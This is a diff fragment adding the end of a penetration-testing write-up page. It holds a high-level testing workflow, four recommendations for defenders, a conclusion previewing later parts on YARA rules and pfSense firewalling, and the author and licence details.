+<p>Typically when conducting these penetration tests I follow this path:</p>
+<pre><code class="language-bash">Network Scan (NMAP) → Search msfconsole → Search ExploitDB → Search GitHub PoC → Attempt Found Exploits
+</code></pre>
+<h2>Recommendations for Defenders</h2>
+<p>On the opposite side the defenders need to try everything in their power to protect the network and the contents of it so it's important that they:</p>
+<ul>
+<li>Correctly issuing permissions to users. They should have the least amount of permissions possible.</li>
+<li>Regular Security Audits against vulnerable machines.</li>
+<li>Patch Management to keep all software up to date on the operating system.</li>
+<li>Logging security information and events that happen on your network.</li>
+</ul>
+<h2>Conclusion</h2>
+<p>Now that we have covered both Linux and Windows machines, in the final part that will be covered in the next respository we will be looking at implementing YARA rules and firewall techniques for both Windows and Linux machines along with rules that we can apply on the pfSense virtual machine to help prevent attackers from outside the network.  Future work will also be covering web application vulnerabilities and how we can leverage exploits to gain access to web applications.</p>
+<h2>Authors</h2>
+<ul>
+<li><a href="https://www.github.com/exo-exe" target="_blank" rel="noopener">@exo-exe</a></li>
+</ul>
+<h2>License</h2>
+<p><a href="https://choosealicense.com/licenses/mit/" target="_blank" rel="noopener">MIT</a></p>
+                </div>
+            </article>
+        </div>
+    </main>
+
+    <footer class="footer">
+        <div class="container">
+            <p>&copy; 2025 exo-exe. All rights reserved. // System online.</p>
+            <p class="note-null">0x00 = null byte. End of string.</p>
+        </div>
+    </footer>
+
+    <script src="../js/script.js"></script>
+</body>
+</html>
